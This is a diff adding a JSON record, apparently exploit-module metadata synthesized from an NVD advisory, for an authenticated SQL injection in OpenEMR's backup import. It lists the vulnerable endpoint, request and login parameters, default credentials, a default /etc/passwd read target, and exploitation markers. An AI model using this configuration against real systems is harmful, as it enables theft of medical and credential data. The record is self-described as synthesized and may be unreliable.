@@ -1,0 +1,78 @@
+{
+    "cve": "CVE-2026-39931",
+    "edb": "",
+    "module_type": "auxiliary",
+    "name": "OpenEMR prior to 8.2.1 Authenticated SQL Injection via Backup Import",
+    "description": "Authenticated SQL injection (CWE-89) in the backup configuration import feature of OpenEMR prior to 8.2.1 (CVE-2026-39931). Administrators with admin or super ACL privileges can upload a crafted SQL file through the form_step=202 parameter in backup.php. The unfiltered shell_exec() call to the mysql command-line client executes arbitrary SQL statements, allowing extraction of credential hashes, modification of access control tables, creation of backdoor accounts, and file writes where MySQL FILE privileges permit.",
+    "author": "AMENDER / Rezwanul Haque",
+    "disclosure_date": "2026-08-03",
+    "poc_source": "nvd-advisory",
+    "poc_url": "https://services.nvd.nist.gov/rest/json/cves/2.0?cveId=CVE-2026-39931",
+    "poc_path": "data/pocs/synth_cve_2026_39931.py",
+    "references": [
+        [
+            "CVE",
+            "2026-39931"
+        ],
+        [
+            "CWE",
+            "89"
+        ],
+        [
+            "URL",
+            "https://jivasecurity.com/writeups/openemr-backup-import-arbitrary-sql-cve-2026-39931"
+        ],
+        [
+            "URL",
+            "https://www.vulncheck.com/advisories/openemr-authenticated-sql-injection-via-backup-php-import-feature"
+        ],
+        [
+            "URL",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-39931"
+        ]
+    ],
+    "vuln_class": "sqli",
+    "vuln_endpoint": "/interface/super/backup.php",
+    "vuln_method": "POST",
+    "vuln_params": {
+        "form_step": "202",
+        "submit": "Continue"
+    },
+    "file_param": "uploadedfile",
+    "auth_endpoint": "/interface/main/main_screen.php?auth=login&site={{site}}",
+    "auth_method": "POST",
+    "auth_params": {
+        "new_login_session_management": "1",
+        "authProvider": "Default",
+        "authUser": "{{user}}",
+        "clearPass": "{{password}}",
+        "languageChoice": "1"
+    },
+    "confirm_pattern": "version()",
+    "confirm_patterns_alt": [
+        "MariaDB",
+        "MySQL",
+        "5.7",
+        "8.0",
+        "10."
+    ],
+    "fail_markers": [
+        "login_screen.php?error=1",
+        "login_screen.php",
+        "Access denied",
+        "not authorized"
+    ],
+    "default_username": "admin",
+    "default_password": "",
+    "default_site": "default",
+    "default_filepath": "/etc/passwd",
+    "target_uri": "/",
+    "login_path": "interface/main/main_screen.php",
+    "login_params": {
+        "new_login_session_management": "1",
+        "authProvider": "Default",
+        "languageChoice": "1"
+    },
+    "synthesized": true,
+    "_notes": "Synthesized from NVD advisory. The backup import feature at backup.php with form_step=202 accepts SQL file uploads and executes them via shell_exec to mysql client without sanitization. Requires admin or super ACL."
+}
